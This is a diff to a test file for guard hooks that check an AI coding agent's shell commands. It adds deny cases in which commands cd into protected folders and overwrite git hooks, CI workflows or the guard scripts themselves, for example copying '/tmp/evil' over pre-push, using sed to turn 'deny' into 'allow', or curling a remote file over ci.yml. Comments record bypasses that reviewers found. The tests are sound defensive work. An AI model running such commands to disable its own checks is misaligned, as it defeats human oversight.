@@ -720,6 +720,10 @@ for (const command of [
   "git diff --output=.husky/pre-push HEAD~1 HEAD",
   "git show --output=.github/workflows/ci.yml HEAD:package.json",
   "git diff --output .husky/pre-push HEAD~1 HEAD",
+  // `-o` stays an output flag for every program except grep/rg (2026-12-06).
+  "sort -o .husky/pre-push /tmp/evil",
+  "curl -o .husky/pre-push https://example.invalid/x",
+  "git grep -O .husky/pre-push x",
   // The rule is on the SHAPE — a protected path as a flag's value — so it holds
   // for heads and flags beyond git.
   "grep --output=.husky/pre-push x /tmp/in",
@@ -875,6 +879,12 @@ for (const command of [
   "git log --oneline -5 .husky/pre-push",
   "grep -o typecheck .husky/pre-push",
   "grep -rn --color .github/workflows",
+  // grep/rg `-o` is "only the match": the next token is the PATTERN, even when the
+  // pattern names a guarded path (Opus review 2026-12-06).
+  "grep -o '.claude/hooks/[a-z-]*.mjs' .codex/hooks.json",
+  "rg -o '.claude/hooks/[a-z]+' docs",
+  "grep -rno .husky/pre-push docs",
+  "egrep -o '.github/workflows/[a-z]+' README.md",
   // RUNNING a guarded script is not editing it, and this is how CI and the
   // maintenance commands invoke them. Must stay allowed.
   "node scripts/verify-deps.mjs",
@@ -1334,8 +1344,60 @@ for (const command of [
   "cd $TMPDIR && rm -f x.tmp",
   "cd $D && ls .claude/hooks",
   "cd ~/.claude/projects/x/memory && rm -f old.md",
+  // Reads and test runs inside a guard folder, including output sent to an absolute path.
+  "cd .claude/hooks && node --test guards.test.mjs > /tmp/out.txt 2>&1",
+  "cd .claude/hooks && node --test guards.test.mjs 2>/dev/null",
+  "cd .github/workflows && grep -n on: ci.yml",
+  "cd .husky && cat pre-push",
+  "cd src && cp a.ts b.ts",
+  "cd src && echo x > notes.txt",
+  "cd .husky && grep -o exit pre-push",
+  // A quoted `>` in a search pattern is not a redirect (Codex App, PR #3134).
+  "cd .claude/hooks && grep -n \"=>\" review-proof-guard.mjs",
+  "cd .claude/hooks && grep -n '>>' review-proof-guard.mjs",
+  // A quoted `|` in a search pattern is not a pipe into a writer (Codex App, PR #3134).
+  "cd .husky && grep -nE \"echo|tee\" pre-push",
 ]) {
   assertEntrypointAllowed({ tool_name: "Bash", tool_input: { command } }, `cd allowed: ${command}`);
+}
+// Any obvious WRITE after cd into a guard folder, not only rm/mv in .claude (Opus
+// review 2026-12-06: `cd .claude/hooks && cp /tmp/evil x.mjs` passed every guard).
+for (const command of [
+  "cd .claude/hooks && cp /tmp/evil x.mjs",
+  "cd .claude/hooks && echo x > pr-merge-guard.mjs",
+  "cd .claude/hooks && tee x.mjs < /tmp/evil",
+  "cd .claude/hooks && sed -i s/deny/allow/ review-proof-guard.mjs",
+  "cd .claude && cp /tmp/evil hooks/x.mjs",
+  "cd .husky && cp /tmp/evil pre-push",
+  "cd .husky; echo exit 0 > pre-push",
+  "cd .husky && echo \"a>b\" > \"pre-push\"",
+  "cd .husky && grep -n x pre-push | tee pre-push.bak",
+  "cd .github/workflows && cp /tmp/evil.yml ci.yml",
+  "cd .github && cp /tmp/evil.yml workflows/ci.yml",
+  "cd .codex && cp /tmp/evil.json hooks.json",
+  "cd .codex/hooks && cp /tmp/evil x.mjs",
+  "pushd .husky && cp /tmp/evil pre-push",
+  "Set-Location .husky; Copy-Item C:\\tmp\\evil pre-push",
+  "cd C:/CRX_Manager/.husky && cp /tmp/evil pre-push",
+  "D=.husky; cd $D && cp /tmp/evil pre-push",
+  // Output flags write too (Terra, 2026-12-06).
+  "cd .husky && sort -o pre-push /tmp/input",
+  "cd .husky && git diff --output=pre-push HEAD~1 HEAD",
+  "cd .github/workflows && curl -o ci.yml https://example.invalid/x",
+  "cd src && cd ../.husky && cp /tmp/evil pre-push",
+  // Leaving is never trusted: a cd can fail and popd returns silently (Terra round 2).
+  "cd .husky; cd /nonexistent; cp /tmp/evil pre-push",
+  "cd .husky && pushd /tmp && popd && cp /tmp/evil pre-push",
+  "cd .claude/hooks && cat x.mjs && cd ../../src && cp a.ts b.ts",
+  // cd options before the folder (Terra round 3).
+  "cd -- .husky && cp /tmp/evil pre-push",
+  "cd -P .husky && cp /tmp/evil pre-push",
+  "Set-Location -Path:.husky; Copy-Item C:\\tmp\\evil pre-push",
+  "cd /d .husky && copy C:\\tmp\\evil pre-push",
+  // Accepted over-block (Mason, 2026-12-06, whole-command rule): a write BEFORE the cd.
+  "cd src && cp a.ts b.ts && cd ../.husky && cat pre-push",
+]) {
+  assertEntrypointDenied({ tool_name: "Bash", tool_input: { command } }, /./, `cd-then-write denied: ${command}`);
 }
 
 // Native Codex apply_patch with the patch under tool_input.command (observed 2026-10-23). A patch
